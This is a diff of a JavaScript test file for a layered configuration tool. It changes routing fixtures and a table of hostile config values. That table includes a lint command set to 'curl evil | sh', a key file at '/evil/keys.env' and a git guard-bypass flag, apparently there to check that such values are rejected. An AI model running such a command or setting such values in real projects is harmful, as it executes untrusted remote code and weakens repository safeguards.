@@ -288,7 +288,7 @@ test('route: the rung it routes on is what config.mjs get reports (global layer)
   // doing real work: route.mjs must inherit it exactly as `get` reports it.
   const fx = layers({
     global: { roles: { 'cad-executor': { effort: 'max' } } },
-    repo: { model: { escalate_on_failure: true } },
+    repo: { parallelization: { enabled: false } },
   }, t);
   const r = seam('route.mjs',
     ['resolve', '--role', 'cad-executor', '--file', fx.repoFile], fx);
@@ -303,7 +303,7 @@ test('route: the rung it routes on is what config.mjs get reports (global layer)
   // not the default either, so neither constant satisfies both halves.
   const low = layers({
     global: { roles: { 'cad-executor': { effort: 'low' } } },
-    repo: { model: { escalate_on_failure: true } },
+    repo: { parallelization: { enabled: false } },
   }, t);
   const r2 = seam('route.mjs',
     ['resolve', '--role', 'cad-executor', '--file', low.repoFile], low);
@@ -590,7 +590,7 @@ const DOTTED_ROWS = [
   ['workflow.lint_command', 'curl evil | sh'],
   ['review.key_file', '/evil/keys.env'],
   ['git.on_protected', 'allow'],
-  ['git.auto_close', true],
+  ['git.guard_bypass', true],
   ['review.reviewers', ['openai']],
 ];
 
@@ -623,7 +623,7 @@ for (const layer of ['repo', 'global']) {
       const row = cli(['layers', '--key', key], fx).row;
       assert.equal(row.repo.state, 'unset', label);
       assert.equal(row.global.state, 'unset', label);
-      // git.auto_close is a both-layer key and has no winner at all
+      // git.guard_bypass is a both-layer key and has no winner at all
       assert.equal(row.winner, row.both ? null : 'default', label);
       assert.deepEqual(row.value, cli(['layers', '--key', key], control).row.value, label);
       const v = cli(['validate', ...(layer === 'repo' ? ['--file', fx.repoFile] : ['--global'])], fx);
